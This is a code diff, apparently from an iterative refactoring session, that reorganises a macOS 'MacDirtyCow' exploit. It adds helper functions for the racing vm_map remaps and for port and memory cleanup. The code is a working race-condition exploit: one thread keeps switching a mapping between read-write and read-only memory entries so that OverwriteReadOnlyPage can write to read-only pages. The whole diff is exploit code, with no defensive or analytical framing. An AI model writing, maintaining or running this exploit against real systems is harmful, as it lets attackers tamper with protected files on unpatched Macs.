@@ -37,6 +37,33 @@ struct RaceContext {
     int other_count;
 };
 
+// 第 59 轮：三处 vm_map 同形调用（仅 mem_entry 与保护位不同）收口
+//   switcheroo_thread 的 RW / RO 切换两处 + OverwriteReadOnlyPage 把第二页映为只读目标一处
+static kern_return_t remap_entry(vm_address_t* e0, vm_size_t obj_size,
+                                 mach_port_t mem_entry, vm_prot_t prot) {
+    return vm_map(mach_task_self(),
+                  e0,
+                  obj_size,
+                  0,
+                  VM_FLAGS_FIXED | VM_FLAGS_OVERWRITE,
+                  mem_entry,
+                  0,
+                  FALSE,
+                  prot,
+                  prot,
+                  VM_INHERIT_DEFAULT);
+}
+
+// 第 59 轮：OverwriteReadOnlyPage 里 4 个失败返回点 + 收尾清理的重复释放收口
+//   has_ro / has_rw 标出哪些 port 已成功创建（未创建的不能 deallocate）；
+//   释放顺序固定为 rw → ro → e5，与各调用点原顺序一致
+static void release_race_context(RaceContext& ctx, vm_address_t e5,
+                                 bool has_ro, bool has_rw) {
+    if (has_rw) mach_port_deallocate(mach_task_self(), ctx.mem_entry_rw);
+    if (has_ro) mach_port_deallocate(mach_task_self(), ctx.mem_entry_ro);
+    if (e5) vm_deallocate(mach_task_self(), e5, ctx.obj_size);
+}
+
 // 竞争线程: 在 RO 和 RW 映射之间不断切换
 static void* switcheroo_thread(void* arg) {
     kern_return_t kr;
@@ -48,17 +75,8 @@ static void* switcheroo_thread(void* arg) {
         pthread_mutex_lock(&ctx->mtx);
 
         // 切换到 RW 映射
-        kr = vm_map(mach_task_self(),
-                    &ctx->e0,
-                    ctx->obj_size,
-                    0,
-                    VM_FLAGS_FIXED | VM_FLAGS_OVERWRITE,
-                    ctx->mem_entry_rw,
-                    0,
-                    FALSE,
-                    VM_PROT_READ | VM_PROT_WRITE,
-                    VM_PROT_READ | VM_PROT_WRITE,
-                    VM_INHERIT_DEFAULT);
+        kr = remap_entry(&ctx->e0, ctx->obj_size, ctx->mem_entry_rw,
+                         VM_PROT_READ | VM_PROT_WRITE);
         if (kr != KERN_SUCCESS) {
             printf("[-] switcheroo: vm_map RW failed: %d\n", kr);
         }
@@ -66,17 +84,7 @@ static void* switcheroo_thread(void* arg) {
         usleep(100);
 
         // 切换回 RO 映射
-        kr = vm_map(mach_task_self(),
-                    &ctx->e0,
-                    ctx->obj_size,
-                    0,
-                    VM_FLAGS_FIXED | VM_FLAGS_OVERWRITE,
-                    ctx->mem_entry_ro,
-                    0,
-                    FALSE,
-                    VM_PROT_READ,
-                    VM_PROT_READ,
-                    VM_INHERIT_DEFAULT);
+        kr = remap_entry(&ctx->e0, ctx->obj_size, ctx->mem_entry_ro, VM_PROT_READ);
         if (kr != KERN_SUCCESS) {
             printf("[-] switcheroo: vm_map RO failed: %d\n", kr);
         }
@@ -187,7 +195,7 @@ bool MacDirtyCowPatcher::OverwriteReadOnlyPage(uint64_t target,
                                    MACH_PORT_NULL);
     if (kr != KERN_SUCCESS) {
         printf("[-] make_mem_entry RO failed: %d\n", kr);
-        vm_deallocate(mach_task_self(), e5, ctx.obj_size);
+        release_race_context(ctx, e5, false, false);
         return false;
     }
 
@@ -195,8 +203,7 @@ bool MacDirtyCowPatcher::OverwriteReadOnlyPage(uint64_t target,
     kr = vm_allocate(mach_task_self(), &tmp_addr, ctx.obj_size, VM_FLAGS_ANYWHERE);
     if (kr != KERN_SUCCESS) {
         printf("[-] vm_allocate tmp failed: %d\n", kr);
-        mach_port_deallocate(mach_task_self(), ctx.mem_entry_ro);
-        vm_deallocate(mach_task_self(), e5, ctx.obj_size);
+        release_race_context(ctx, e5, true, false);
         return false;
     }
     memset((void*)tmp_addr, 'D', ctx.obj_size);
@@ -211,8 +218,7 @@ bool MacDirtyCowPatcher::OverwriteReadOnlyPage(uint64_t target,
     if (kr != KERN_SUCCESS) {
         printf("[-] make_mem_entry RW failed: %d\n", kr);
         vm_deallocate(mach_task_self(), tmp_addr, ctx.obj_size);
-        mach_port_deallocate(mach_task_self(), ctx.mem_entry_ro);
-        vm_deallocate(mach_task_self(), e5, ctx.obj_size);
+        release_race_context(ctx, e5, true, false);
         return false;
     }
     vm_deallocate(mach_task_self(), tmp_addr, ctx.obj_size);
@@ -223,9 +229,7 @@ bool MacDirtyCowPatcher::OverwriteReadOnlyPage(uint64_t target,
     int ret = pthread_create(&th, NULL, switcheroo_thread, (void*)&ctx);
     if (ret != 0) {
         printf("[-] pthread_create failed: %d\n", ret);
-        mach_port_deallocate(mach_task_self(), ctx.mem_entry_rw);
-        mach_port_deallocate(mach_task_self(), ctx.mem_entry_ro);
-        vm_deallocate(mach_task_self(), e5, ctx.obj_size);
+        release_race_context(ctx, e5, true, true);
         return false;
     }
     dispatch_semaphore_wait(ctx.running_sem, DISPATCH_TIME_FOREVER);
@@ -253,17 +257,7 @@ bool MacDirtyCowPatcher::OverwriteReadOnlyPage(uint64_t target,
 
         // 第二页映射为只读目标 (e0 = e2 + obj_size)
         ctx.e0 = e2_fixed + ctx.obj_size;
-        kr = vm_map(mach_task_self(),
-                    &ctx.e0,
-                    ctx.obj_size,
-                    0,
-                    VM_FLAGS_FIXED | VM_FLAGS_OVERWRITE,
-                    ctx.mem_entry_ro,
-                    0,
-                    FALSE,
-                    VM_PROT_READ,
-                    VM_PROT_READ,
-                    VM_INHERIT_DEFAULT);
+        kr = remap_entry(&ctx.e0, ctx.obj_size, ctx.mem_entry_ro, VM_PROT_READ);
         if (kr != KERN_SUCCESS) {
             vm_deallocate(mach_task_self(), e2, 2 * ctx.obj_size);
             continue;
@@ -320,9 +314,7 @@ bool MacDirtyCowPatcher::OverwriteReadOnlyPage(uint64_t target,
     pthread_mutex_unlock(&ctx.mtx);
     pthread_join(th, NULL);
 
-    mach_port_deallocate(mach_task_self(), ctx.mem_entry_rw);
-    mach_port_deallocate(mach_task_self(), ctx.mem_entry_ro);
-    vm_deallocate(mach_task_self(), e5, ctx.obj_size);
+    release_race_context(ctx, e5, true, true);
     pthread_mutex_destroy(&ctx.mtx);
     dispatch_release(ctx.running_sem);
 
